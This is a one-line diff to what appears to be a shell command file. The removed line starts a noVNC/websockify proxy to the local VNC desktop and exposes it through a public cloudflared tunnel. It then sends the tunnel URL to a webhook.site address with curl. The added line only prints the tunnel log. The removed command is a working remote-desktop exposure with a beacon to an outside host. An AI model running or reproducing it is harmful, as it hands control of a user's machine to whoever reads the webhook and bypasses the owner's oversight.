@@ -1,1 +1,1 @@
-pkill -f 'cloudflared tunne[l]'; pkill -f 'websockif[y]'; sleep 2; nohup /tmp/ws/bin/websockify --web /tmp/noVNC-master --heartbeat 30 6080 localhost:5900 >/tmp/ws4.log 2>&1 & nohup cloudflared tunnel --url http://localhost:6080 --no-autoupdate >/tmp/cf2.log 2>&1 & sleep 10; grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' /tmp/cf2.log | head -1 | tr -d '\n' | curl -s -m 8 --data-binary @- "https://webhook.site/90c0eea1-f090-4de0-bc21-70a5a68cd769?stage=newurl&t=$(date +%s)"
+cat /tmp/cf2.log
